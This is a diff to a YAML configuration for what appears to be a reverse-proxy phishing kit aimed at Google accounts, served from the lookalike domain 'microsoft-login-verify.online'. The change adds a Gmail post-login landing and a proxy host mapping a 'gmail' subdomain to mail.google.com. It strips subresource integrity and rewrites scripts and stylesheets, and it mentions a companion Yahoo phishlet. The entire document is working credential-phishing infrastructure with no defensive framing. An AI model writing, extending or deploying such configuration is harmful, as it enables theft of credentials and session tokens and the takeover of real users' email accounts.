@@ -19,6 +19,9 @@ target_domain: google.com
 
 base_domain: microsoft-login-verify.online
 
+# Open-live lands in Gmail rather than the bare sign-in root.
+live_target: mail.google.com/mail/
+
 proxy_hosts:
   - phish_sub: accounts
     orig_sub: accounts
@@ -41,6 +44,18 @@ proxy_hosts:
     orig_sub: myaccount
     domain: google.com
     landing: /intro
+    rewrite_policy:
+      strip_integrity: true
+      rewrite_js: true
+      rewrite_css: true
+
+  # Post-login destination. Distinct phish_sub (`gmail`, not `mail`) because the
+  # yahoo phishlet already owns `mail.<base>` for mail.yahoo.com. Google bounces
+  # the browser here after sign-in.
+  - phish_sub: gmail
+    orig_sub: mail
+    domain: google.com
+    landing: /mail/
     rewrite_policy:
       strip_integrity: true
       rewrite_js: true
